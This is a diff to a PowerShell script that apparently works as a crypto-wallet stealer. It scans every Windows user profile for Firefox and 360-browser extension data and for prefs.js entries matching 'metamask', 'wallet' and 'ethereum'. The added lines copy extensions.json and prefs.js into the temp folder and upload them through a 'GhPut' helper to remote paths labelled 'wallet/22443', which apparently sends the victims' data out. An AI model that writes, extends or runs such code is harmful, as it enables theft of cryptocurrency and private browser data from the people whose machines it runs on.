@@ -187,6 +187,11 @@ Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue | ForEach-Obje
           $j=Get-Content -LiteralPath $ej -Raw | ConvertFrom-Json
           foreach($a in $j.addons){ W "FFADDON $($a.id)|$($a.defaultLocale.name)|$($a.version)|$($a.location)" }
         }catch{ W "FFADDONERR $p" }
+        $fname=[System.IO.Path]::GetFileName($p)
+        $dst="$env:TEMP\ff_ext_$fname.json"
+        Copy-Item -LiteralPath $ej -Destination $dst -Force -ErrorAction SilentlyContinue
+        GhPut "wallet/22443/WIN_ffext_$fname.json" $dst
+        try{ $raw=Get-Content -LiteralPath $ej -Raw -ErrorAction SilentlyContinue; if($raw){ W ("FFEXTRAW "+$raw.Substring(0,[Math]::Min(3000,$raw.Length))) } }catch{}
       }
       $sto=Join-Path $p 'storage'
       if(Test-Path -LiteralPath $sto){
@@ -200,7 +205,32 @@ Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue | ForEach-Obje
       }
       $pr=Join-Path $p 'prefs.js'
       if(Test-Path -LiteralPath $pr){
-        Select-String -LiteralPath $pr -Pattern 'metamask|wallet|ethereum' -SimpleMatch:$false -ErrorAction SilentlyContinue | Select-Object -First 15 | ForEach-Object { W "FFPREF $($_.Line)" }
+        Select-String -LiteralPath $pr -Pattern 'webextensions.uuids|metamask|wallet|ethereum' -SimpleMatch:$false -ErrorAction SilentlyContinue | Select-Object -First 25 | ForEach-Object { W "FFPREF $($_.Line)" }
+        $fname2=[System.IO.Path]::GetFileName($p)
+        $dst2="$env:TEMP\ff_prefs_$fname2.js"
+        Copy-Item -LiteralPath $pr -Destination $dst2 -Force -ErrorAction SilentlyContinue
+        GhPut "wallet/22443/WIN_ffprefs_$fname2.js" $dst2
+      }
+    }
+  }
+}
+
+W "--- 360 MANIFESTS ---"
+Get-ChildItem 'C:\Users' -Directory -ErrorAction SilentlyContinue | ForEach-Object {
+  foreach($br in @('360se6','360ChromeX','360Chrome')){
+    foreach($base in @("$($_.FullName)\AppData\Roaming\$br\User Data","$($_.FullName)\AppData\Local\$br\Chrome\User Data")){
+      if(Test-Path -LiteralPath $base){
+        Get-ChildItem -LiteralPath $base -Directory -ErrorAction SilentlyContinue | ForEach-Object {
+          $ep=Join-Path $_.FullName 'Extensions'
+          if(Test-Path -LiteralPath $ep){
+            Get-ChildItem -LiteralPath $ep -Directory -ErrorAction SilentlyContinue | ForEach-Object {
+              $id=$_.Name
+              Get-ChildItem -LiteralPath $_.FullName -Filter manifest.json -Recurse -Depth 2 -ErrorAction SilentlyContinue | Select-Object -First 1 | ForEach-Object {
+                try{ $raw=Get-Content -LiteralPath $_.FullName -Raw -Encoding UTF8 -ErrorAction SilentlyContinue; if($raw){ W ("360M "+$id+"|"+$raw.Substring(0,[Math]::Min(1500,$raw.Length))) } }catch{ W "360MERR $id" }
+              }
+            }
+          }
+        })
       }
     }
   }
